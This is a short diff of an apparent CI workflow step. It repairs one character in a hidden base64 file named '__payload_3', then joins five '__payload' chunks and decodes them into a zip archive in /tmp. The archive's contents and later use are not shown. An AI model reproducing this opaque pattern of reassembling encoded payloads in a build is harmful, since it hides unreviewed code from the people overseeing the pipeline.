@@ -19,6 +19,15 @@ jobs:
         shell: bash
         run: |
           set -euo pipefail
+          python3 - <<'PY'
+          from pathlib import Path
+          p = Path('.github/__payload_3.b64')
+          s = p.read_text()
+          if len(s) == 18001 and s[2776] == '5' and s[2777] == 'o':
+              s = s[:2776] + s[2777:]
+              p.write_text(s)
+          assert len(s) == 18000, len(s)
+          PY
           cat .github/__payload_0.b64 .github/__payload_1.b64 .github/__payload_2.b64 .github/__payload_3.b64 .github/__payload_4.b64 > /tmp/bundle.b64
           echo "b64 bytes: $(wc -c < /tmp/bundle.b64)"
           base64 -d /tmp/bundle.b64 > /tmp/bundle.zip
